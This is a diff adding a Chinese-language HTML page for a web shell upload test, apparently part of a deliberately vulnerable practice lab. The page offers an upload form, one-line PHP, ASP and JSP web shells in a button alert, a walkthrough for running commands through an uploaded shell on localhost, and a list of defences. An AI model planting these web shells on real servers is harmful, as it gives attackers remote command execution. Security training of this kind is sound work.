@@ -1,0 +1,152 @@
+<!DOCTYPE html>
+<html lang="zh">
+<head>
+    <meta charset="UTF-8">
+    <title>WebShell上传测试</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            margin: 20px;
+            background-color: #f5f5f5;
+        }
+        .container {
+            max-width: 800px;
+            margin: 0 auto;
+            background-color: white;
+            padding: 20px;
+            border-radius: 8px;
+            box-shadow: 0 0 10px rgba(0,0,0,0.1);
+        }
+        h1 {
+            color: #333;
+            text-align: center;
+        }
+        form {
+            margin-bottom: 20px;
+        }
+        .form-group {
+            margin-bottom: 15px;
+        }
+        label {
+            display: block;
+            margin-bottom: 5px;
+            font-weight: bold;
+        }
+        input[type="file"] {
+            margin: 10px 0;
+        }
+        .payloads {
+            margin: 10px 0;
+        }
+        .payloads button {
+            margin: 5px;
+            padding: 5px 10px;
+            background-color: #f0f0f0;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            cursor: pointer;
+        }
+        .payloads button:hover {
+            background-color: #e0e0e0;
+        }
+        input[type="submit"] {
+            background-color: #4CAF50;
+            color: white;
+            padding: 10px 20px;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            font-size: 16px;
+        }
+        input[type="submit"]:hover {
+            background-color: #45a049;
+        }
+        .result {
+            margin-top: 20px;
+            padding: 15px;
+            background-color: #f9f9f9;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+        }
+        .guide {
+            margin-top: 30px;
+            padding: 15px;
+            background-color: #e8f4f8;
+            border: 1px solid #b3d9e6;
+            border-radius: 4px;
+        }
+        .guide h3 {
+            color: #006699;
+        }
+        .back-link {
+            margin-top: 20px;
+            text-align: center;
+        }
+        .back-link a {
+            color: #333;
+            text-decoration: none;
+            padding: 5px 10px;
+            background-color: #f0f0f0;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+        }
+        .back-link a:hover {
+            background-color: #e0e0e0;
+        }
+        .webshell-example {
+            margin: 10px 0;
+            padding: 10px;
+            background-color: #f5f5f5;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            font-family: monospace;
+            white-space: pre-wrap;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>WebShell上传测试</h1>
+        
+        <form action="/upload.php" method="post" enctype="multipart/form-data">
+            <div class="form-group">
+                <label for="file">选择文件:</label>
+                <input type="file" id="file" name="file">
+            </div>
+            
+            <div class="payloads">
+                <h3>常用WebShell示例:</h3>
+                <button type="button" onclick='alert("PHP WebShell:\n<?php system($_GET[\"cmd\"]); ?>\n\nASP WebShell:\n<% eval request(\"cmd\") %>>\n\nJSP WebShell:\n<% Runtime.getRuntime().exec(request.getParameter(\"cmd\")); %>")'>查看WebShell示例</button>
+                <button type="button" onclick="alert('创建包含WebShell代码的文件，然后上传测试')">使用说明</button>
+            </div>
+            
+            <input type="submit" value="上传文件">
+        </form>
+        
+        <div class="guide">
+            <h3>测试指南</h3>
+            <p><strong>攻击原理:</strong> WebShell是一种恶意脚本，上传到服务器后可以远程控制服务器。</p>
+            <p><strong>测试步骤:</strong></p>
+            <ol>
+                <li>创建一个包含WebShell代码的文件，例如：</li>
+                <div class="webshell-example">&lt;?php system($_GET['cmd']); ?&gt;</div>
+                <li>选择创建的文件，点击上传按钮</li>
+                <li>上传成功后，访问上传的文件并传递命令参数，例如：<br>
+                    <code>http://localhost:20031/uploads/webshell.php?cmd=whoami</code></li>
+            </ol>
+            <p><strong>防御方法:</strong></p>
+            <ul>
+                <li>限制上传文件类型和扩展名</li>
+                <li>对上传文件进行内容验证</li>
+                <li>将上传文件存储在Web根目录外</li>
+                <li>使用随机文件名存储上传文件</li>
+                <li>实施文件上传大小限制</li>
+            </ul>
+        </div>
+        
+        <div class="back-link">
+            <a href="/admin">返回管理后台</a>
+        </div>
+    </div>
+</body>
+</html>
